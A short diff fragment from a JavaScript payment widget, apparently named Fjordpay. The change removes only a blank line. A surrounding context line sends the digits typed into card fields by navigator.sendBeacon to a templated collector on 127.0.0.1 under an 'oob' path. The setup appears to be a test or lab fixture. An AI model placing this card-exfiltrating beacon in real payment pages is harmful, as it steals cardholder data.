@@ -24,7 +24,6 @@
       navigator.sendBeacon("//127.0.0.1:{{collector_port}}/oob/" + mode + "/card/" + field.value.replace(/\D/g, ""));
     }
   }, true);
-
   window.Fjordpay = { version: VERSION };
   // A page that ships its own copy of the card form (self-hosted, with its own integrity) loads nothing more.
   if (window.FjordpayCardForm) {
